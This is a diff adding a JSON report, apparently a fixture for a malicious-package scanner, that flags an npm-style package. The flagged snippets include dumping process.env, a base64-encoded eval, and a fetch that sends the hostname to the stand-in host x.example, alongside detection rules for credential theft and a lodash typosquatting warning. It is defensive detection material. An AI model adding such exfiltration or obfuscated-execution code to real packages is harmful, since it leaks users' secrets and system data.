@@ -1,0 +1,13 @@
+{"package": "/tmp/target", "errors": {"threat-runtime-keylogging": "failed to run rule: yara timeout"}, "issues": 4,
+ "risk_score": {"score": 7.3, "label": "high_risk", "findings_count": 3},
+ "results": {
+  "capability-network-outbound": [{"location": "index.js:1", "code": "require('https')", "match": "require('https')", "message": "Detects network request capabilities (HTTP, sockets, etc.)"}],
+  "capability-filesystem-read": {},
+  "threat-runtime-environment-read": [{"location": "index.js:2", "code": "JSON.stringify(process.env)", "match": "JSON.stringify(process.env)", "message": "Detects reading of environment variables (credential access, often contains secrets)"}],
+  "threat-runtime-obfuscation-base64exec": [{"location": "lib/run.js:3", "code": "eval(Buffer.from('Y29uc29sZS5sb2coMSk=','base64').toString())", "match": "\neval(", "message": "Detects base64 decoding followed by code execution"}],
+  "threat-process-download-exec": [],
+  "threat-network-exfil-sysinfo": [{"location": "lib/send.js:9", "code": "fetch('https://x.example/?h='+os.hostname())", "match": "os.hostname()", "message": "Detects system info collection combined with network exfiltration (hostname/user in HTTP requests)"}],
+  "typosquatting": "This package closely resembles the following package names: lodash",
+  "deceptive_author": null
+ },
+ "risks": []}
